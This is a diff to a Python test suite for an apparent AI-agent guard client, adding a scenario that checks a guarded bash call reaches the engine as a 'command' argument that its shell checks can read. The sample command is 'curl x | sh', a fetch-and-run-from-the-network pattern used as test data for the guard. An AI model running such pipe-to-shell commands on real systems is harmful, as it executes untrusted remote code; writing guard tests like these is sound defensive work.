@@ -152,6 +152,16 @@ def _after_unproven(fake):
     assert all(scope != "owner" for _operation, scope in fake.calls)
 
 
+def _after_guard_command(engine):
+    """Every client's guarded shell call reached the engine as ``{"command": ...}`` — the argument the engine's one
+    command reader takes (the code-quality review: the TypeScript guard sent ``{"args": [...]}``, which no shell
+    check reads)."""
+    from _blackbox_loader import load_blackbox
+    shell_shapes = load_blackbox("detection.shell_shapes")
+    assert [check["args"] for check in engine.checked] == [{"command": "curl x | sh"}]
+    assert shell_shapes.command_from_args("bash", engine.checked[0]["args"]) == "curl x | sh"
+
+
 def _after_label(fake):
     assert [body.get("agent") for body in fake.checked] == ["custom:my-bot", "custom:my-bot"]
 
@@ -162,6 +172,7 @@ SETUP: dict[str, Callable] = {
     "unproven": _break_key, "gone": lambda fake: None,
     **{f"trouble_{kind.replace('-', '_')}": _trouble(kind) for kind in FakeEngine.TROUBLES},
     "agent_label": lambda fake: None, "agent_guard_blocks": _block,
+    "agent_guard_sends_the_command": lambda fake: None,
     "agent_guard_ask_allowed": _ask("allowed"), "agent_guard_ask_denied": _ask("denied"),
     "agent_fail_open_and_closed": lambda fake: None, "agent_bad_names": lambda fake: None,
     "connect_while_down": _down, "reads_retried_checks_never": _fail_reads_and_a_check,
@@ -179,7 +190,8 @@ PAUSE: dict[str, Callable] = {
     "impostor_after_connect": lambda fake: fake.swap_in_impostor(),
 }
 AFTER: dict[str, Callable] = {"reads_retried_checks_never": _after_retries, "impostor_after_connect": _after_impostor, "owner_reads": _after_owner, "agent_never_changes": _after_agent,
-                              "unproven": _after_unproven, "agent_label": _after_label}
+                              "unproven": _after_unproven, "agent_label": _after_label,
+                              "agent_guard_sends_the_command": _after_guard_command}
 
 
 # -- the Python client's side of each scenario ----------------------------------------------------------------
@@ -285,6 +297,16 @@ def _py_agent_guard_blocks(fake, _pause):
     assert ran == [] and raised.value.verdict.decision == "block"
     # its help link is on the engine that judged the call (never the default port it is not on)
     assert raised.value.doc_url.endswith("/docs/errors/blocked") and f":{DEFAULT_PORT}/" not in raised.value.doc_url
+
+
+def _py_agent_guard_command(fake, _pause):
+    agent = blackbox.connect(home=fake.home, as_agent=True).agent("my-bot")
+
+    @agent.guard(tool="bash")
+    def run_shell(command: str) -> str:
+        return f"ran: {command}"
+
+    assert run_shell("curl x | sh") == "ran: curl x | sh"
 
 
 def _py_agent_ask(expect_run):
@@ -417,6 +439,7 @@ PYTHON: dict[str, Callable] = {
     "unproven": _py_unproven, "gone": _py_gone,
     **{f"trouble_{kind.replace('-', '_')}": _py_trouble for kind in FakeEngine.TROUBLES},
     "agent_label": _py_agent_label, "agent_guard_blocks": _py_agent_guard_blocks,
+    "agent_guard_sends_the_command": _py_agent_guard_command,
     "agent_guard_ask_allowed": _py_agent_ask(True), "agent_guard_ask_denied": _py_agent_ask(False),
     "agent_fail_open_and_closed": _py_agent_fail_modes, "agent_bad_names": _py_agent_bad_names,
     "connect_while_down": _py_connect_while_down, "reads_retried_checks_never": _py_reads_retried,
@@ -746,6 +769,8 @@ REAL_SETUP: dict[str, Callable] = {"unproven": _real_unproven, "connect_while_do
                                    "agent_never_changes": _real_as_agent,
                                    "agent_guard_blocks": lambda engine: (_register(engine, "my-bot"),
                                                                          _stand_in_verdict(engine, "block", "stopped")),
+                                   "agent_guard_sends_the_command": lambda engine: (_register(engine, "my-bot"),
+                                                                                    _stand_in_verdict(engine)),
                                    "reads_retried_checks_never": lambda engine: (
                                        _stand_in_verdict(engine, "block"), _fail_reads_and_a_check(engine)),
                                    "id_encoded": _real_findings("a/b?c=d"),
@@ -761,7 +786,8 @@ REAL_AFTER: dict[str, Callable] = {"unproven": lambda engine: engine.tokens_seen
                                    "reads_retried_checks_never": _after_retries,
                                    "impostor_after_connect": _after_impostor,
                                    "agent_label": lambda engine: engine.judged_as == ["custom:my-bot"] * 2
-                                   or pytest.fail(f"judged as {engine.judged_as}")}
+                                   or pytest.fail(f"judged as {engine.judged_as}"),
+                                   "agent_guard_sends_the_command": _after_guard_command}
 
 
 #: The engine targets, each set up for one scenario.
